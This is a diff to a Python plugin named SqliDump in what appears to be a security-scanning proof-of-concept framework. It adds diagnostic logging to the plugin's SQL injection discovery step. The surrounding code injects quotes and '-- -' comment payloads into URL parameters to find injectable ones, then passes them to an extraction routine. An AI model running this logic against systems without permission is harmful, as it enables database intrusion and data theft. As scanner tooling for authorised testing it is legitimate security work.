@@ -121,18 +121,21 @@ class SqliDump(PocPlugin):
         if isinstance(own, str) and own and own not in targets:
             targets.insert(0, own)
 
+        diag = []
         for url in targets[:MAX_ENDPOINTS]:
-            found = self._break(ctx, url)
+            found = self._break(ctx, url, diag)
             if found is None:
                 continue
             name, quote, base, mode = found
             self._exploit(ctx, url, name, quote, base, mode)
             return
 
+        _artifact(ctx, "sqli-break.txt", "\n".join(diag) or "no candidate")
         ctx.emit(
             title="No injectable parameter found by extraction",
             severity=Severity.INFO, status=Status.OBSERVED, confidence="low",
             category="poc.sqli", url=str(own or ""), method="GET",
+            evidence="\n".join(diag[:40]),
             description="Every parameter of every candidate endpoint was tried "
                         "with an opening quote and none produced a database error "
                         "or a reversible change.",
@@ -142,11 +145,15 @@ class SqliDump(PocPlugin):
 
     # -- discovery ------------------------------------------------------- #
 
-    def _break(self, ctx: PocContext, url: str):
+    def _break(self, ctx: PocContext, url: str, diag: list):
         base = ctx.http.get(url)
         if base is None or base.blocked or base.error or base.status >= 400:
+            diag.append("BASE " + url + " -> "
+                        + str(getattr(base, "status", "?"))
+                        + " " + str(_size(base) if base is not None else 0))
             return None
         if _marker(base.text):
+            diag.append("BASE already carries a marker")
             return None
 
         names = [k for k, _ in parse_qsl(urlsplit(url).query,
@@ -164,16 +171,26 @@ class SqliDump(PocPlugin):
                 elif _changed(base, broken):
                     mode = "delta"
                 if not mode:
+                    diag.append(name + quote + " base=" + str(base.status) + "/"
+                                + str(_size(base)) + " got=" + str(broken.status)
+                                + "/" + str(_size(broken)) + " no-change")
                     continue
 
                 healed = ctx.http.get(
                     _rebuild(url, name, original + quote + "-- -"))
                 if healed is None or healed.error or healed.blocked:
+                    diag.append(name + quote + " mode=" + mode
+                                + " healed-unreachable")
                     continue
-                restored = _restored(base, healed)
-                if not restored:
+                if not _restored(base, healed):
                     if mode == "delta" or _marker(healed.text):
+                        diag.append(name + quote + " mode=" + mode + " healed="
+                                    + str(healed.status) + "/"
+                                    + str(_size(healed)) + " not-restored")
                         continue
+                diag.append(name + quote + " mode=" + mode + " healed="
+                            + str(healed.status) + "/" + str(_size(healed))
+                            + " MATCH")
                 return name, quote, base, mode
         return None
 
